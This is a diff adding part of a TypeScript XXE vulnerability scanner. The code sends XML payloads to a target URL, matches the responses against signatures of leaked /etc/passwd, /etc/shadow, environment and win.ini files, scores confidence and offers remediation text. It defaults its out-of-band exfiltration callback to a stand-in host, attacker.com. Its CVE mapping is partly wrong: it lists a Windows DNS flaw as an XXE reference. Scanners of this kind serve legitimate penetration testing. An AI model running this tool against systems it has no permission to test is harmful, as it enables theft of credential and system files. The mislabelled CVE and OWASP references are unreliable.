+   806→  private readonly unixFileSignatures: Map<string, RegExp[]> = new Map([
+   807→    ['passwd', [
+   808→      /^root:.*:0:0:/m,
+   809→      /daemon:.*:1:1:/m,
+   810→      /bin:(?!.*cache)/m,
+   811→      /nobody:.*:.*:.*:/m,
+   812→      /www-data:.*:.*:.*:/m,
+   813→      /sshd:.*:.*:.*:/m,
+   814→      /mysql:.*:.*:.*:/m,
+   815→      /\/bin\/bash/m,
+   816→      /\/bin\/sh/m,
+   817→      /\/usr\/sbin\/nologin/m,
+   818→      /\/bin\/sync/m,
+   819→      /\/bin\/false/m,
+   820→    ]],
+   821→    ['shadow', [
+   822→      /root:\$[0-9a-zA-Z\$\.]{20,}:/m,
+   823→      /\$1\$[a-zA-Z0-9\/.]{8,}\$/m,
+   824→      /\$5\$round/m,
+   825→      /\$6\$round/m,
+   826→      /^[^:]+:\$[0-9a-zA-Z\$]/m,
+   827→    ]],
+   828→    ['hosts', [
+   829→      /127\.0\.0\.1\s+localhost/m,
+   830→      /::1\s+localhost/m,
+   831→      /255\.255\.255\.255\b/m,
+   832→      /broadcasthost/m,
+   833→    ]],
+   834→    ['hostname', [
+   835→      /^[a-zA-Z0-9][a-zA-Z0-9.-]{0,253}$/m,
+   836→    ]],
+   837→    ['resolv.conf', [
+   838→      /nameserver\s+\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}/m,
+   839→      /nameserver\s+[a-zA-Z0-9.-]+/m,
+   840→      /search\s+.+/m,
+   841→    ]],
+   842→    ['issue', [
+   843→      /(Ubuntu|Debian|CentOS|Red Hat|Fedora|Arch Linux)/i,
+   844→      /Kernel \r?\n/i,
+   845→    ]],
+   846→    ['environ', [
+   847→      /PATH=/m,
+   848→      /HOME=/m,
+   849→      /USER=/m,
+   850→      /DOCUMENT_ROOT=/m,
+   851→      /HTTP_USER_AGENT=/m,
+   852→    ]],
+   853→    ['version', [
+   854→      /Linux version \d+\.\d+\.\d+/m,
+   855→      /gcc version/m,
+   856→    ]],
+   857→  ]);
+   858→
+   859→  // Windows file content signatures
+   860→  private readonly windowsFileSignatures: Map<string, RegExp[]> = new Map([
+   861→    ['win.ini', [
+   862→      /\[fonts\]/i,
+   863→      /\[extensions\]/i,
+   864→      /\[files\]/i,
+   865→      /\[mail\]/i,
+   866→      /\[MCI extensions\]/i,
+   867→      /for 16-bit app support/i,
+   868→    ]],
+   869→    ['boot.ini', [
+   870→      /\[boot loader\]/i,
+   871→      /\[operating systems\]/i,
+   872→      /timeout=\d+/i,
+   873→      /default=multi/i,
+   874→      /ARCPath/i,
+   875→    ]],
+   876→    ['hosts', [
+   877→      /127\.0\.0\.1\s+localhost/i,
+   878→      /localhost/i,
+   879→    ]],
+   880→    ['sam', [
+   881→      /SAM database file/i,
+   882→      /registry/i,
+   883→      /security account manager/i,
+   884→    ]],
+   885→  ]);
+   886→
+   887→  // Error patterns that indicate XXE processing occurred
+   888→  private readonly errorPatterns: RegExp[] = [
+   889→    /XML(?: parsing)? error/i,
+   890→    /entity.*not found/i,
+   891→    /undeclared entity/i,
+   892→    /reference to undeclared entity/i,
+   893→    /failed to parse/i,
+   894→    /syntax error/i,
+   895→    /premature end of data/i,
+   896→    /invalid byte.*position/i,
+   897→    /invalid character/i,
+   898→    /encoding error/i,
+   899→    /input ended before/i,
+   900→    /expected.*found/i,
+   901→    /error.*line \d+/i,
+   902→    /error.*column \d+/i,
+   903→    /could not resolve entity/i,
+   904→    /cannot load resource/i,
+   905→    /resource.*not found/i,
+   906→    /connection refused/i,
+   907→    /connection timed out/i,
+   908→    /no such file or directory/i,
+   909→    /permission denied/i,
+   910→    /access is denied/i,
+   911→    /system identifier.*required/i,
+   912→    /external entity/i,
+   913→    /doctype/i,
+   914→    /dtd/i,
+   915→    /entity.*expansion/i,
+   916→    /entity.*limit/i,
+   917→    /denied/i,
+   918→    /blocked/i,
+   919→    /security/i,
+   920→    /unsafe/i,
+   921→    /xxe/i,
+   922→    /xml external/i,
+   923→  ];
+   924→
+   925→  /**
+   926→   * Check response for real file content signatures
+   927→   */
+   928→  checkForFileContent(responseBody: string, targetFile: string, osType: TargetOS): {
+   929→    matched: boolean;
+   930→    evidence: string;
+   931→    pattern: string;
+   932→    detectedFile: string;
+   933→  } {
+   934→    const patterns = osType === TargetOS.WINDOWS ? this.windowsFileSignatures : this.unixFileSignatures;
+   935→
+   936→    // First try to match against specific target file
+   937→    for (const [fileName, regexList] of patterns) {
+   938→      if (targetFile.toLowerCase().includes(fileName.toLowerCase())) {
+   939→        for (const regex of regexList) {
+   940→          const match = responseBody.match(regex);
+   941→          if (match && match[0]) {
+   942→            return {
+   943→              matched: true,
+   944→              evidence: match[0].substring(0, 300),
+   945→              pattern: regex.source,
+   946→              detectedFile: fileName,
+   947→            };
+   948→          }
+   949→        }
+   950→      }
+   951→    }
+   952→
+   953→    // Generic check across all known patterns
+   954→    for (const [fileName, regexList] of patterns) {
+   955→      for (const regex of regexList) {
+   956→        const match = responseBody.match(regex);
+   957→        if (match && match[0]) {
+   958→          return {
+   959→            matched: true,
+   960→            evidence: match[0].substring(0, 300),
+   961→            pattern: regex.source,
+   962→            detectedFile: fileName,
+   963→          };
+   964→        }
+   965→      }
+   966→    }
+   967→
+   968→    return { matched: false, evidence: '', pattern: '', detectedFile: '' };
+   969→  }
+   970→
+   971→  /**
+   972→   * Check for base64 encoded file content in response
+   973→   */
+   974→  checkForBase64Content(responseBody: string): { found: boolean; decodedContent?: string } {
+   975→    // Look for substantial base64 strings
+   976→    const base64Pattern = /[A-Za-z0-9+/]{50,}={0,2}/g;
+   977→    const matches = responseBody.match(base64Pattern);
+   978→
+   979→    if (matches) {
+   980→      for (const match of matches) {
+   981→        try {
+   982→          const decoded = Buffer.from(match, 'base64').toString('utf-8');
+   983→          
+   984→          // Check if decoded content looks like a known file format
+   985→          if (/^root:.*:0:0:/m.test(decoded) || 
+   986→              /^\[fonts\]/im.test(decoded) ||
+   987→              /127\.0\.0\.1\s+localhost/m.test(decoded) ||
+   988→              /<\?php/m.test(decoded)) {
+   989→            return {
+   990→              found: true,
+   991→              decodedContent: decoded.substring(0, 500),
+   992→            };
+   993→          }
+   994→        } catch {
+   995→          // Ignore decoding errors
+   996→        }
+   997→      }
+   998→    }
+   999→
+  1000→    return { found: false };
+  1001→  }
+  1002→
+  1003→  /**
+  1004→   * Check for error messages indicating XXE processing
+  1005→   */
+  1006→  checkForErrors(responseBody: string): { hasError: boolean; errorMessages: string[] } {
+  1007→    const errors: string[] = [];
+  1008→
+  1009→    for (const pattern of this.errorPatterns) {
+  1010→      const match = responseBody.match(pattern);
+  1011→      if (match && match[0]) {
+  1012→        errors.push(match[0]);
+  1013→      }
+  1014→    }
+  1015→
+  1016→    return {
+  1017→      hasError: errors.length > 0,
+  1018→      errorMessages: errors.slice(0, 10),
+  1019→    };
+  1020→  }
+  1021→
+  1022→  /**
+  1023→   * Check for DoS indicators (very slow response, massive expansion)
+  1024→   */
+  1025→  checkForDosIndicators(
+  1026→    responseTime: number,
+  1027→    normalResponseTime: number,
+  1028→    responseSize: number
+  1029→  ): { likelyDos: boolean; reason: string } {
+  1030→    // Significant time increase suggests entity expansion
+  1031→    if (responseTime > normalResponseTime * 10 && responseTime > 5000) {
+  1032→      return {
+  1033→        likelyDos: true,
+  1034→        reason: `Response time (${responseTime}ms) significantly exceeds baseline (${normalResponseTime}ms)`,
+  1035→      };
+  1036→    }
+  1037→
+  1038→    // Massive response size indicates expansion
+  1039→    if (responseSize > 10000000) {
+  1040→      return {
+  1041→        likelyDos: true,
+  1042→        reason: `Response size (${responseSize} bytes) suggests entity expansion DoS`,
+  1043→      };
+  1044→    }
+  1045→
+  1046→    return { likelyDos: false, reason: '' };
+  1047→  }
+  1048→
+  1049→  /**
+  1050→   * Calculate confidence score based on all indicators
+  1051→   */
+  1052→  calculateConfidence(
+  1053→    statusCode: number,
+  1054→    responseBody: string,
+  1055→    fileContentMatch: { matched: boolean },
+  1056→    base64Check: { found: boolean },
+  1057→    errorCheck: { hasError: boolean },
+  1058→    responseTime: number,
+  1059→    baselineTime: number
+  1060→  ): number {
+  1061→    let confidence = 0;
+  1062→
+  1063→    // Status code analysis
+  1064→    if (statusCode === 200) confidence += 0.2;
+  1065→    else if (statusCode === 400 || statusCode === 500) confidence += 0.15;
+  1066→    else if (statusCode === 403 || statusCode === 404) confidence += 0.05;
+  1067→
+  1068→    // File content match is strongest indicator
+  1069→    if (fileContentMatch.matched) confidence += 0.45;
+  1070→
+  1071→    // Base64 encoded content is strong indicator
+  1072→    if (base64Check.found) confidence += 0.35;
+  1073→
+  1074→    // Error messages can indicate XXE processing
+  1075→    if (errorCheck.hasError) {
+  1076→      const relevantErrors = errorCheck.errorMessages.filter(e =>
+  1077→        /entity|xml|dtd|parse|external/i.test(e)
+  1078→      );
+  1079→      confidence += Math.min(0.2, relevantErrors.length * 0.05);
+  1080→    }
+  1081→
+  1082→    // Time-based analysis
+  1083→    const timeRatio = responseTime / Math.max(baselineTime, 1);
+  1084→    if (timeRatio > 3 && timeRatio < 20) confidence += 0.1;
+  1085→
+  1086→    return Math.min(1.0, confidence);
+  1087→  }
+  1088→
+  1089→  /**
+  1090→   * Detect OS from payload content
+  1091→   */
+  1092→  detectOSFromPayload(payload: string): TargetOS {
+  1093→    if (payload.toLowerCase().includes('win.ini') || 
+  1094→        payload.toLowerCase().includes('c:\\') ||
+  1095→        payload.toLowerCase().includes('boot.ini')) {
+  1096→      return TargetOS.WINDOWS;
+  1097→    }
+  1098→    if (payload.includes('/etc/') || payload.includes('/proc/')) {
+  1099→      return TargetOS.UNIX;
+  1100→    }
+  1101→    return TargetOS.BOTH;
+  1102→  }
+  1103→}
+  1104→
+  1105→// ============================================================================
+  1106→// Production HTTP Client
+  1107→// ============================================================================
+  1108→
+  1109→/**
+  1110→ * HTTP client for making real requests to targets
+  1111→ */
+  1112→class XXEHttpClient {
+  1113→  private defaultHeaders: Record<string, string> = {
+  1114→    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+  1115→    'Accept': '*/*',
+  1116→    'Accept-Language': 'en-US,en;q=0.5',
+  1117→    'Connection': 'keep-alive',
+  1118→  };
+  1119→
+  1120→  private timeout: number;
+  1121→  private maxResponseSize: number;
+  1122→
+  1123→  constructor(timeout: number = 15000, maxResponseSize: number = 5242880) {
+  1124→    this.timeout = timeout;
+  1125→    this.maxResponseSize = maxResponseSize;
+  1126→  }
+  1127→
+  1128→  /**
+  1129→   * Send XML payload to target and get real response
+  1130→   */
+  1131→  async sendXml(
+  1132→    url: string,
+  1133→    xmlData: string,
+  1134→    contentType: ContentType,
+  1135→    method: string = 'POST',
+  1136→    extraHeaders?: Record<string, string>
+  1137→  ): Promise<{
+  1138→    status: number;
+  1139→    headers: Headers;
+  1140→    body: string;
+  1141→    time: number;
+  1142→    success: boolean;
+  1143→    error?: string;
+  1144→  }> {
+  1145→    const startTime = Date.now();
+  1146→
+  1147→    try {
+  1148→      const headers = {
+  1149→        ...this.defaultHeaders,
+  1150→        'Content-Type': contentType,
+  1151→        ...extraHeaders,
+  1152→      };
+  1153→
+  1154→      const options: RequestInit = {
+  1155→        method,
+  1156→        headers,
+  1157→        body: method !== 'GET' ? xmlData : undefined,
+  1158→        redirect: 'follow',
+  1159→        signal: AbortSignal.timeout(this.timeout),
+  1160→      };
+  1161→
+  1162→      const response = await fetch(url, options);
+  1163→
+  1164→      let responseBody = '';
+  1165→      try {
+  1166→        const contentTypeHeader = response.headers.get('content-type') || '';
+  1167→        
+  1168→        if (contentTypeHeader.includes('image') || contentTypeHeader.includes('binary')) {
+  1169→          responseBody = `[Binary content: ${contentTypeHeader}, Size: ${response.headers.get('content-length') || 'unknown'} bytes]`;
+  1170→        } else {
+  1171→          const buffer = await response.arrayBuffer();
+  1172→          responseBody = new TextDecoder().decode(buffer).substring(0, this.maxResponseSize);
+  1173→        }
+  1174→      } catch {
+  1175→        responseBody = '[Unable to read response body]';
+  1176→      }
+  1177→
+  1178→      const endTime = Date.now();
+  1179→
+  1180→      return {
+  1181→        status: response.status,
+  1182→        headers: response.headers,
+  1183→        body: responseBody,
+  1184→        time: endTime - startTime,
+  1185→        success: true,
+  1186→      };
+  1187→    } catch (error) {
+  1188→      const endTime = Date.now();
+  1189→
+  1190→      let errorMessage = 'Unknown error';
+  1191→      if (error instanceof Error) {
+  1192→        if (error.name === 'AbortError') {
+  1193→          errorMessage = `Request timed out after ${this.timeout}ms`;
+  1194→        } else {
+  1195→          errorMessage = error.message;
+  1196→        }
+  1197→      }
+  1198→
+  1199→      return {
+  1200→        status: 0,
+  1201→        headers: new Headers(),
+  1202→        body: '',
+  1203→        time: endTime - startTime,
+  1204→        success: false,
+  1205→        error: errorMessage,
+  1206→      };
+  1207→    }
+  1208→  }
+  1209→}
+  1210→
+  1211→// ============================================================================
+  1212→// Main Scanner Class - Production Implementation
+  1213→// ============================================================================
+  1214→
+  1215→/**
+  1216→ * XML External Entity (XXE) Vulnerability Scanner - Production Ready
+  1217→ */
+  1218→export class XXEScanner {
+  1219→  private payloadDatabase: XXEPayloadDatabase;
+  1220→  private patternMatcher: XXEPatternMatcher;
+  1221→  private httpClient: XXEHttpClient;
+  1222→  private config: Required<Omit<XXEScannerConfig, 'includePayloadTypes' | 'excludePayloadTypes'>> & {
+  1223→    includePayloadTypes: XXEPayloadType[];
+  1224→    excludePayloadTypes: XXEPayloadType[];
+  1225→  };
+  1226→
+  1227→  constructor(config: XXEScannerConfig) {
+  1228→    this.payloadDatabase = new XXEPayloadDatabase();
+  1229→    this.patternMatcher = new XXEPatternMatcher();
+  1230→    this.httpClient = new XXEHttpClient(config.timeout || 15000);
+  1231→
+  1232→    // Update OOB URLs if provided
+  1233→    if (config.oobCallbackUrl || config.oobCallbackDomain) {
+  1234→      this.payloadDatabase.updateOobUrls(
+  1235→        config.oobCallbackUrl || 'http://attacker.com/callback',
+  1236→        config.oobCallbackDomain || 'attacker.com'
+  1237→      );
+  1238→    }
+  1239→
+  1240→    this.config = {
+  1241→      targetUrl: config.targetUrl,
+  1242→      method: config.method || 'POST',
+  1243→      headers: config.headers || {},
+  1244→      timeout: config.timeout || 15000,
+  1245→      concurrency: config.concurrency || 5,
+  1246→      targetOS: config.targetOS || TargetOS.BOTH,
+  1247→      includePayloadTypes: config.includePayloadTypes || [],
+  1248→      excludePayloadTypes: config.excludePayloadTypes || [],
+  1249→      oobCallbackUrl: config.oobCallbackUrl || '',
+  1250→      oobCallbackDomain: config.oobCallbackDomain || '',
+  1251→      enableDosTesting: config.enableDosTesting ?? false,
+  1252→      followRedirects: config.followRedirects !== undefined ? config.followRedirects : true,
+  1253→      customTargetFiles: config.customTargetFiles || [],
+  1254→      maxPayloadsPerType: config.maxPayloadsPerType || 20,
+  1255→      verboseLogging: config.verboseLogging ?? false,
+  1256→    };
+  1257→  }
+  1258→
+  1259→  /**
+  1260→   * Run a full XXE scan against the target with real HTTP requests
+  1261→   */
+  1262→  async scan(): Promise<XXEScanResult> {
+  1263→    const startTime = Date.now();
+  1264→
+  1265→    // Get filtered payloads
+  1266→    const payloads = this.payloadDatabase.getFiltered(
+  1267→      this.config.includePayloadTypes.length > 0 ? this.config.includePayloadTypes : undefined,
+  1268→      this.config.excludePayloadTypes.length > 0 ? this.config.excludePayloadTypes : undefined,
+  1269→      this.config.maxPayloadsPerType
+  1270→    );
+  1271→
+  1272→    // Get baseline response for comparison
+  1273→    const baseline = await this.getBaselineResponse();
+  1274→
+  1275→    const results: XXEPayloadResult[] = [];
+  1276→    let vulnerabilitiesFound = 0;
+  1277→    const totalPayloadsTested = this.countTotalPayloads(payloads);
+  1278→
+  1279→    // Test each payload type
+  1280→    for (const [type, typePayloads] of payloads) {
+  1281→      if (this.config.verboseLogging) {
+  1282→        console.log(`[XXE Scanner] Testing ${typePayloads.length} payloads of type: ${type}`);
+  1283→      }
+  1284→
+  1285→      const typeResults = await this.testPayloads(type, typePayloads, baseline);
+  1286→      results.push(...typeResults);
+  1287→      vulnerabilitiesFound += typeResults.filter(r => r.vulnerable).length;
+  1288→    }
+  1289→
+  1290→    const scanDuration = Date.now() - startTime;
+  1291→
+  1292→    return {
+  1293→      target: this.config.targetUrl,
+  1294→      timestamp: new Date().toISOString(),
+  1295→      totalPayloadsTested,
+  1296→      vulnerabilitiesFound,
+  1297→      results,
+  1298→      summary: this.generateSummary(results, scanDuration),
+  1299→      detectedOS: this.config.targetOS,
+  1300→      baselineResponse: baseline,
+  1301→    };
+  1302→  }
+  1303→
+  1304→  /**
+  1305→   * Quick scan with essential payloads only
+  1306→   */
+  1307→  async quickScan(): Promise<XXEScanResult> {
+  1308→    const quickConfig: XXEScannerConfig = {
+  1309→      ...this.config,
+  1310→      includePayloadTypes: [
+  1311→        XXEPayloadType.BASIC_FILE_READ,
+  1312→        XXEPayloadType.PARAMETER_ENTITY,
+  1313→        XXEPayloadType.ERROR_BASED,
+  1314→        XXEPayloadType.PHP_WRAPPER,
+  1315→      ],
+  1316→      maxPayloadsPerType: 5,
+  1317→    };
+  1318→
+  1319→    const quickScanner = new XXEScanner(quickConfig);
+  1320→    return quickScanner.scan();
+  1321→  }
+  1322→
+  1323→  /**
+  1324→   * Get baseline response for comparison
+  1325→   */
+  1326→  private async getBaselineResponse(): Promise<BaselineInfo> {
+  1327→    try {
+  1328→      const response = await this.httpClient.sendXml(
+  1329→        this.config.targetUrl,
+  1330→        '<test>baseline</test>',
+  1331→        ContentType.APPLICATION_XML,
+  1332→        this.config.method,
+  1333→        this.config.headers
+  1334→      );
+  1335→
+  1336→      return {
+  1337→        statusCode: response.status,
+  1338→        bodyLength: response.body.length,
+  1339→        responseTime: response.time,
+  1340→        bodySnippet: response.body.substring(0, 500),
+  1341→      };
+  1342→    } catch {
+  1343→      return {
+  1344→        statusCode: 0,
+  1345→        bodyLength: 0,
+  1346→        responseTime: 0,
+  1347→        bodySnippet: '',
+  1348→      };
+  1349→    }
+  1350→  }
+  1351→
+  1352→  /**
+  1353→   * Test a batch of payloads
+  1354→   */
+  1355→  private async testPayloads(
+  1356→    type: XXEPayloadType,
+  1357→    payloads: { xml: string; contentType: ContentType }[],
+  1358→    baseline: BaselineInfo
+  1359→  ): Promise<XXEPayloadResult[]> {
+  1360→    const results: XXEPayloadResult[] = [];
+  1361→    const batchSize = this.config.concurrency;
+  1362→
+  1363→    for (let i = 0; i < payloads.length; i += batchSize) {
+  1364→      const batch = payloads.slice(i, i + batchSize);
+  1365→      const batchResults = await Promise.allSettled(
+  1366→        batch.map(payload => this.testSinglePayload(type, payload, baseline))
+  1367→      );
+  1368→
+  1369→      for (const result of batchResults) {
+  1370→        if (result.status === 'fulfilled') {
+  1371→          results.push(result.value);
+  1372→        }
+  1373→      }
+  1374→    }
+  1375→
+  1376→    return results;
+  1377→  }
+  1378→
+  1379→  /**
+  1380→   * Test a single XXE payload with real HTTP request
+  1381→   */
+  1382→  private async testSinglePayload(
+  1383→    type: XXEPayloadType,
+  1384→    payload: { xml: string; contentType: ContentType },
+  1385→    baseline: BaselineInfo
+  1386→  ): Promise<XXEPayloadResult> {
+  1387→    try {
+  1388→      // Make real HTTP request to target
+  1389→      const response = await this.httpClient.sendXml(
+  1390→        this.config.targetUrl,
+  1391→        payload.xml,
+  1392→        payload.contentType,
+  1393→        this.config.method,
+  1394→        this.config.headers
+  1395→      );
+  1396→
+  1397→      if (!response.success) {
+  1398→        return {
+  1399→          payloadType: type,
+  1400→          payload: payload.xml.substring(0, 500),
+  1401→          contentType: payload.contentType,
+  1402→          vulnerable: false,
+  1403→          confidence: 0,
+  1404→          evidence: response.error,
+  1405→          responseCode: 0,
+  1406→          responseTime: response.time,
+  1407→        };
+  1408→      }
+  1409→
+  1410→      // Determine target OS from payload
+  1411→      const targetOS = this.patternMatcher.detectOSFromPayload(payload.xml);
+  1412→
+  1413→      // Analyze response for file content
+  1414→      const fileContentMatch = this.patternMatcher.checkForFileContent(
+  1415→        response.body,
+  1416→        payload.xml,
+  1417→        targetOS
+  1418→      );
+  1419→
+  1420→      // Check for base64 encoded content
+  1421→      const base64Check = this.patternMatcher.checkForBase64Content(response.body);
+  1422→
+  1423→      // Check for error messages
+  1424→      const errorCheck = this.patternMatcher.checkForErrors(response.body);
+  1425→
+  1426→      // Calculate confidence score
+  1427→      const confidence = this.patternMatcher.calculateConfidence(
+  1428→        response.status,
+  1429→        response.body,
+  1430→        fileContentMatch,
+  1431→        base64Check,
+  1432→        errorCheck,
+  1433→        response.time,
+  1434→        baseline.responseTime
+  1435→      );
+  1436→
+  1437→      // Determine if vulnerable
+  1438→      const isVulnerable = this.determineVulnerability(
+  1439→        response.status,
+  1440→        response.body,
+  1441→        fileContentMatch,
+  1442→        base64Check,
+  1443→        errorCheck,
+  1444→        confidence,
+  1445→        response.time
+  1446→      );
+  1447→
+  1448→      return {
+  1449→        payloadType: type,
+  1450→        payload: payload.xml.substring(0, 500),
+  1451→        contentType: payload.contentType,
+  1452→        vulnerable: isVulnerable,
+  1453→        confidence,
+  1454→        evidence: fileContentMatch.evidence || base64Check.decodedContent || errorCheck.errorMessages.join('; ') || undefined,
+  1455→        responseCode: response.status,
+  1456→        responseSize: response.body.length,
+  1457→        responseTime: response.time,
+  1458→        matchedPattern: fileContentMatch.pattern || undefined,
+  1459→        detectedFileContent: fileContentMatch.evidence || base64Check.decodedContent,
+  1460→        errorMessages: errorCheck.hasError ? errorCheck.errorMessages : undefined,
+  1461→        responseBodySnippet: response.body.substring(0, 1000),
+  1462→      };
+  1463→    } catch (error) {
+  1464→      return {
+  1465→        payloadType: type,
+  1466→        payload: payload.xml.substring(0, 500),
+  1467→        contentType: payload.contentType,
+  1468→        vulnerable: false,
+  1469→        confidence: 0,
+  1470→        evidence: error instanceof Error ? error.message : 'Unknown error',
+  1471→      };
+  1472→    }
+  1473→  }
+  1474→
+  1475→  /**
+  1476→   * Determine if response indicates vulnerability
+  1477→   */
+  1478→  private determineVulnerability(
+  1479→    statusCode: number,
+  1480→    responseBody: string,
+  1481→    fileContentMatch: { matched: boolean },
+  1482→    base64Check: { found: boolean },
+  1483→    errorCheck: { hasError: boolean },
+  1484→    confidence: number,
+  1485→    responseTime: number
+  1486→  ): boolean {
+  1487→    // Direct file content match is definitive
+  1488→    if (fileContentMatch.matched && confidence >= 0.5) {
+  1489→      return true;
+  1490→    }
+  1491→
+  1492→    // Base64 encoded file content
+  1493→    if (base64Check.found && confidence >= 0.4) {
+  1494→      return true;
+  1495→    }
+  1496→
+  1497→    // High confidence from multiple indicators
+  1498→    if (confidence >= 0.7) {
+  1499→      return true;
+  1500→    }
+  1501→
+  1502→    // Error-based detection with moderate confidence
+  1503→    if (errorCheck.hasError && confidence >= 0.45) {
+  1504→      // Check for specifically relevant errors
+  1505→      const relevantErrors = errorCheck.errorMessages?.filter(e =>
+  1506→        /entity|xxe|external|dtd/i.test(e)
+  1507→      );
+  1508→      if (relevantErrors && relevantErrors.length > 0) {
+  1509→        return true;
+  1510→      }
+  1511→    }
+  1512→
+  1513→    return false;
+  1514→  }
+  1515→
+  1516→  /**
+  1517→   * Count total payloads
+  1518→   */
+  1519→  private countTotalPayloads(payloads: Map<XXEPayloadType, { xml: string; contentType: ContentType }[]>): number {
+  1520→    let total = 0;
+  1521→    for (const [, typePayloads] of payloads) {
+  1522→      total += typePayloads.length;
+  1523→    }
+  1524→    return total;
+  1525→  }
+  1526→
+  1527→  /**
+  1528→   * Generate scan summary
+  1529→   */
+  1530→  private generateSummary(results: XXEPayloadResult[], duration: number): XXEScanSummary {
+  1531→    const byPayloadType: Record<string, { tested: number; found: number }> = {};
+  1532→    const bySeverity: Record<Severity, number> = {
+  1533→      critical: 0,
+  1534→      high: 0,
+  1535→      medium: 0,
+  1536→      low: 0,
+  1537→      info: 0,
+  1538→    };
+  1539→
+  1540→    for (const result of results) {
+  1541→      // Type stats
+  1542→      const typeName = result.payloadType;
+  1543→      if (!byPayloadType[typeName]) {
+  1544→        byPayloadType[typeName] = { tested: 0, found: 0 };
+  1545→      }
+  1546→      byPayloadType[typeName].tested++;
+  1547→      if (result.vulnerable) {
+  1548→        byPayloadType[typeName].found++;
+  1549→
+  1550→        // Severity classification
+  1551→        if (result.confidence >= 0.85) bySeverity.critical++;
+  1552→        else if (result.confidence >= 0.7) bySeverity.high++;
+  1553→        else if (result.confidence >= 0.5) bySeverity.medium++;
+  1554→        else if (result.confidence >= 0.3) bySeverity.low++;
+  1555→        else bySeverity.info++;
+  1556→      }
+  1557→    }
+  1558→
+  1559→    // Top vulnerabilities
+  1560→    const topVulnerabilities = results
+  1561→      .filter(r => r.vulnerable)
+  1562→      .sort((a, b) => b.confidence - a.confidence)
+  1563→      .slice(0, 10);
+  1564→
+  1565→    // Generate vulnerability reports
+  1566→    const vulnerabilities = this.generateVulnerabilities(results);
+  1567→
+  1568→    return {
+  1569→      byPayloadType,
+  1570→      bySeverity,
+  1571→      topVulnerabilities,
+  1572→      scanDuration: duration,
+  1573→      vulnerabilities,
+  1574→    };
+  1575→  }
+  1576→
+  1577→  /**
+  1578→   * Generate vulnerability reports from results
+  1579→   */
+  1580→  private generateVulnerabilities(results: XXEPayloadResult[]): XXEVulnerability[] {
+  1581→    const vulnerabilities: XXEVulnerability[] = [];
+  1582→
+  1583→    for (const result of results.filter(r => r.vulnerable)) {
+  1584→      const vuln: XXEVulnerability = {
+  1585→        id: `XXE-${Date.now()}-${Math.random().toString(36).substr(2, 9)}`,
+  1586→        type: 'XML External Entity (XXE)',
+  1587→        severity: this.getSeverityFromConfidence(result.confidence),
+  1588→        title: `${result.payloadType.replace(/_/g, ' ')} Vulnerability Detected`,
+  1589→        description: `XXE vulnerability detected using ${result.payloadType} payload. Confidence: ${(result.confidence * 100).toFixed(1)}%`,
+  1590→        payload: result.payload,
+  1591→        contentType: result.contentType,
+  1592→        evidence: result.evidence || 'No evidence captured',
+  1593→        confidence: result.confidence,
+  1594→        remediation: this.getRemediation(result.payloadType),
+  1595→        cveReferences: this.getCVEs(result.payloadType),
+  1596→        owaspCategory: 'A04:2021-Insecure Design',
+  1597→        impact: {
+  1598→          dataExposure: !!result.detectedFileContent,
+  1599→          dosPossible: result.responseTime && result.responseTime > 10000,
+  1600→          ssrfPossible: [XXEPayloadType.BLIND_OOB_HTTP, XXEPayloadType.BLIND_OOB_DNS, XXEPayloadType.EXTERNAL_DTD].includes(result.payloadType),
+  1601→        },
+  1602→      };
+  1603→
+  1604→      vulnerabilities.push(vuln);
+  1605→    }
+  1606→
+  1607→    return vulnerabilities;
+  1608→  }
+  1609→
+  1610→  private getSeverityFromConfidence(confidence: number): Severity {
+  1611→    if (confidence >= 0.85) return Severity.CRITICAL;
+  1612→    if (confidence >= 0.7) return Severity.HIGH;
+  1613→    if (confidence >= 0.5) return Severity.MEDIUM;
+  1614→    if (confidence >= 0.3) return Severity.LOW;
+  1615→    return Severity.INFO;
+  1616→  }
+  1617→
+  1618→  private getRemediation(payloadType: XXEPayloadType): string {
+  1619→    const remediations: Record<XXEPayloadType, string> = {
+  1620→      [XXEPayloadType.BASIC_FILE_READ]: 'Disable DTD processing in XML parser. Use parser configurations that disable external entities. Configure XML parser with features like disallow-doctype-decl=true.',
+  1621→      [XXEPayloadType.PARAMETER_ENTITY]: 'Disable parameter entity processing. Use a secure XML configuration that prevents external entity expansion.',
+  1622→      [XXEPayloadType.BLIND_OOB_HTTP]: 'Block outbound HTTP requests from the server. Implement network segmentation. Disable external entity loading.',
+  1623→      [XXEPayloadType.BLIND_OOB_DNS]: 'Monitor and block suspicious DNS queries. Disable external entity resolution.',
+  1624→      [XXEPayloadType.UTF7_ENCODED]: 'Enforce strict character encoding validation. Reject non-standard encodings.',
+  1625→      [XXEPayloadType.UTF16_ENCODED]: 'Validate and normalize all Unicode input before XML parsing.',
+  1626→      [XXEPayloadType.CONTENT_TYPE_XML]: 'Validate Content-Type header strictly. Only process XML with expected content types.',
+  1627→      [XXEPayloadType.CONTENT_TYPE_MODIFIED]: 'Do not rely on Content-Type for security decisions. Always validate input structure regardless of declared type.',
+  1628→      [XXEPayloadType.FILE_UPLOAD_SVG]: 'Sanitize uploaded SVG files. Parse XML with external entities disabled. Consider using image re-encoding.',
+  1629→      [XXEPayloadType.SOAP_ENVELOPE]: 'Configure SOAP framework to disable DTD processing. Use WS-Security standards.',
+  1630→      [XXEPayloadType.ERROR_BASED]: 'Configure generic error messages. Do not expose internal error details. Disable verbose XML error reporting.',
+  1631→      [XXEPayloadType.PHP_WRAPPER]: 'Disable dangerous PHP wrappers in php.ini (allow_url_fopen=Off, allow_url_include=Off). Use libxml_disable_entity_loader(true).',
+  1632→      [XXEPayloadType.EXTERNAL_DTD]: 'Block external DTD loading. Configure XML catalog to use local DTDs only.',
+  1633→    };
+  1634→
+  1635→    return remediations[payloadType] || 'Review and harden XML parser configuration. Disable external entity processing.';
+  1636→  }
+  1637→
+  1638→  private getCVEs(payloadType: XXEPayloadType): string[] {
+  1639→    const cveMap: Record<XXEPayloadType, string[]> = {
+  1640→      [XXEPayloadType.BASIC_FILE_READ]: ['CVE-2022-23952', 'CVE-2021-35218', 'CVE-2020-1350'],
+  1641→      [XXEPayloadType.PARAMETER_ENTITY]: ['CVE-2020-1350', 'CVE-2019-17571'],
+  1642→      [XXEPayloadType.BLIND_OOB_HTTP]: ['CVE-2019-17571', 'CVE-2021-35218'],
+  1643→      [XXEPayloadType.BLIND_OOB_DNS]: ['CVE-2021-35218'],
+  1644→      [XXEPayloadType.UTF7_ENCODED]: ['CVE-2017-9805', 'CVE-2016-3704'],
